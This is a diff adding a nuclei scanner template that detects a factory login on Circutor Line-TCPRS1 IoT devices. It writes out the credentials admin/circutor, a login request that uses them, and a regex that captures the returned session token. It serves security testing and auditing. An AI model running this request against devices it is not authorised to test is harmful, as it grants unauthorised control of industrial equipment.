@@ -1,0 +1,52 @@
+id: circutor-default-login
+name: Circutor Line-TCPRS1 - Default Login
+author: s4e-io
+severity: high
+description: A default login was discovered on a Circutor Line-TCPRS1 device. An attacker can obtain access to user accounts, access sensitive information, modify data, and execute unauthorized operations.
+tags:
+- circutor
+- iot
+- tcprs1
+- default-login
+- vuln
+- nuclei
+references:
+- https://circutor.com/en/products/line-tcprs1/
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/v1/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json;charset=UTF-8
+
+
+    {"Username":"{{username}}","Password":"{{password}}"}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - circutor
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:"Token"\s*:\s*"eyJ[a-zA-Z0-9]{10,}\.eyJ[a-zA-Z0-9]{10,}\.[a-zA-Z0-9_\-]{10,}")
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
+  extractors:
+  - type: regex
+    name: token
+    group: 1
+    regex:
+    - (?-ms:"Token"\s*:\s*"(eyJ[a-zA-Z0-9]{10,}\.eyJ[a-zA-Z0-9]{10,}\.[a-zA-Z0-9_\-]{10,})")
